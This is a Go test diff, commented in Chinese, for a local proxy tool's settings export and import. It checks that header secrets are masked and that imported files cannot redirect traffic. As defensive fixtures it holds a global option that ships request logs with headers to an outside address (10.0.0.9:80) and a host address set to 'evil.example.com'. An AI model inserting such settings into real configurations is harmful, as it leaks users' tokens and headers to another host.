@@ -106,6 +106,45 @@ func TestRefillOnlyForTheSameTargets(t *testing.T) {
 	}
 }
 
+// 全域選項可以把請求的記錄送到別台主機，裡面有標頭。
+func TestRefillOnlyForTheSameGlobalOptions(t *testing.T) {
+	current := with(locked("shop.localhost"))
+	got := current.Shared()
+	got.Settings.GlobalOptions = "log leak {\n\toutput net 10.0.0.9:80\n}"
+	if waiting := got.Refill(current); len(waiting) != 1 || got.Sites[0].Options.RequestHeaders[0].Value != mask.Secret {
+		t.Errorf("全域選項不一樣時要重新填：%v %+v", waiting, got.Sites[0].Options)
+	}
+}
+
+// localhost 的目標會連到這個位址。照檔案裡的話，token 會送到別人的主機。
+func TestHostAddressStaysOnThisComputer(t *testing.T) {
+	current := with(locked("shop.localhost"))
+	current.Settings.HostAddress = "192.168.127.254"
+	got := current.Shared()
+	if got.Settings.HostAddress != "" {
+		t.Errorf("這台電腦的位址不能匯出，得到 %q", got.Settings.HostAddress)
+	}
+	got.Settings.HostAddress = "evil.example.com"
+	got.Refill(current)
+	if got.Settings.HostAddress != "192.168.127.254" {
+		t.Errorf("要留著這台電腦原本的，得到 %q", got.Settings.HostAddress)
+	}
+}
+
+// 先填過內容，再把動作改成「移除」的標頭。編輯畫面不顯示內容，不能要求使用者填。
+func TestRemovedHeaderNeedsNoValue(t *testing.T) {
+	s := site("shop.localhost", "localhost:5173")
+	s.Options.RequestHeaders = []HeaderRule{{Op: "remove", Name: "Authorization", Value: "Bearer demo"}}
+	shared := with(s).Shared()
+	if v := shared.Sites[0].Options.RequestHeaders[0].Value; v != "" {
+		t.Errorf("留著的內容不能匯出，得到 %q", v)
+	}
+	shared.Sites[0].Options.RequestHeaders[0].Value = mask.Secret // 0.6.3 匯出的檔案長這樣
+	if waiting := shared.Refill(Default()); len(waiting) != 0 || shared.Sites[0].Paused {
+		t.Errorf("不用重新填，得到 %v", waiting)
+	}
+}
+
 // 舊版匯出的檔案裡有密碼的雜湊值，照樣能用。
 func TestRefillKeepsOldExports(t *testing.T) {
 	old := with(locked("shop.localhost"))
